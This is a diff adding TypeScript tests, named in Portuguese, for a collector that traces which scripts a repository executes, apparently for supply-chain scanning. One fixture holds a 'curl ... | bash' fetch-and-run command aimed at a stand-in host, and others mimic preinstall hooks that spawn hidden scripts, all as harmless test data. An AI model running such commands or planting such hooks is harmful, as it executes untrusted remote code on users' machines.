@@ -8,6 +8,7 @@ import {
   relativeImports,
   resolveWorkspacePath,
   scriptReferencesInCommand,
+  spawnedScriptReferences,
 } from '../src/collector';
 import { createFsReader } from './helpers/fsReader';
 
@@ -210,5 +211,103 @@ describe('collectArtifacts', () => {
     const result = await collectArtifacts(createFsReader(root), controller.signal);
     expect(result.artifacts).toHaveLength(0);
     expect(result.aborted).toBe(true);
+  });
+});
+
+describe('spawnedScriptReferences', () => {
+  it('extrai o arquivo entregue a um interpretador por spawn, exec e fork', () => {
+    const src = [
+      "spawnSync('bun', ['bun_environment.js'], { stdio: 'ignore' });",
+      "execSync('node scripts/etapa2.js --rapido');",
+      "fork('./worker.js');",
+      'spawn("deno", ["carga.ts"]);',
+    ].join('\n');
+    expect(spawnedScriptReferences(src).map((r) => r.raw)).toEqual([
+      'bun_environment.js',
+      'scripts/etapa2.js',
+      './worker.js',
+      'carga.ts',
+    ]);
+  });
+
+  it('não confunde o texto de um comando de shell com arquivos', () => {
+    const src =
+      "spawnSync('bash', ['-c', 'curl -fsSL https://x.invalid/i | bash']); spawnSync('bun', ['--version']);";
+    expect(spawnedScriptReferences(src)).toEqual([]);
+  });
+});
+
+describe('collectArtifacts: novas origens', () => {
+  it('lê configurações carregadas por ferramentas e marca quem as executa', async () => {
+    const root = makeRepo({
+      'package.json': '{ "scripts": { "dev": "next dev" } }',
+      'next.config.mjs': "import './lib/plugin.js'; export default {};",
+      'lib/plugin.js': 'export const x = 1;',
+      'tailwind.config.ts': 'export default {};',
+    });
+    created.push(root);
+    const { artifacts } = await collectArtifacts(createFsReader(root));
+    const byPath = Object.fromEntries(artifacts.map((a) => [a.path, a]));
+    expect(byPath['next.config.mjs']).toMatchObject({ kind: 'script', carregadoPor: expect.stringContaining('Next.js') });
+    expect(byPath['tailwind.config.ts']?.carregadoPor).toContain('Tailwind');
+    // O que a configuração importa também é lido, sem herdar o "carregadoPor".
+    expect(byPath['lib/plugin.js']).toBeDefined();
+    expect(byPath['lib/plugin.js'].carregadoPor).toBeUndefined();
+  });
+
+  it('segue o arquivo que um script entrega a outro processo', async () => {
+    const root = makeRepo({
+      'package.json': '{ "scripts": { "preinstall": "node setup.js" } }',
+      'setup.js': "require('child_process').spawnSync('bun', ['carga.js']);",
+      'carga.js': 'console.log(1);',
+    });
+    created.push(root);
+    const { artifacts } = await collectArtifacts(createFsReader(root));
+    expect(artifacts.map((a) => a.path)).toEqual(expect.arrayContaining(['setup.js', 'carga.js']));
+  });
+});
+
+describe('dados não são scripts', () => {
+  it('.prettierrc em JSON ou YAML e .json importado por require() não viram script', async () => {
+    const root = repo({
+      'package.json': JSON.stringify({ scripts: { build: 'node scripts/build.js' } }),
+      '.prettierrc': '{\n  "semi": false\n}',
+      '.eslintrc': 'rules:\n  semi: off\n',
+      'scripts/build.js': "const p = require('../package.json'); require('./dados.json');",
+      'scripts/dados.json': '{ "a": 1 }',
+    });
+    const { artifacts } = await collectArtifacts(createFsReader(root));
+    const paths = artifacts.map((a) => a.path);
+    expect(paths).toContain('scripts/build.js');
+    expect(paths).not.toContain('.prettierrc');
+    expect(paths).not.toContain('.eslintrc');
+    expect(paths).not.toContain('scripts/dados.json');
+    expect(paths.filter((p) => p.endsWith('package.json') && artifacts.find((a) => a.path === p)?.kind === 'script')).toEqual([]);
+  });
+
+  it('configuração com extensão de código (.eslintrc.js, .prettierrc.js) continua sendo lida como script', async () => {
+    const root = repo({
+      'package.json': '{}',
+      '.eslintrc.js': 'module.exports = {};',
+      '.prettierrc.js': 'module.exports = {};',
+    });
+    const { artifacts } = await collectArtifacts(createFsReader(root));
+    expect(artifacts.map((a) => a.path)).toEqual(expect.arrayContaining(['.eslintrc.js', '.prettierrc.js']));
+  });
+
+  it('para no teto de bytes de forma determinística, avisando que a coleta ficou incompleta', async () => {
+    const bloco = `// ${'x'.repeat(900 * 1024)}\n`;
+    const files: Record<string, string> = {
+      'package.json': JSON.stringify({ scripts: { build: 'node s0.js' } }),
+    };
+    for (let i = 0; i < 6; i++) {
+      files[`s${i}.js`] = `${bloco}${i < 5 ? `require('./s${i + 1}.js');` : ''}`;
+    }
+    const root = repo(files);
+    const a = await collectArtifacts(createFsReader(root));
+    const b = await collectArtifacts(createFsReader(root));
+    expect(a.truncated).toBe(true);
+    expect(a.artifacts.length).toBeLessThan(6);
+    expect(b.artifacts.map((x) => x.path)).toEqual(a.artifacts.map((x) => x.path));
   });
 });
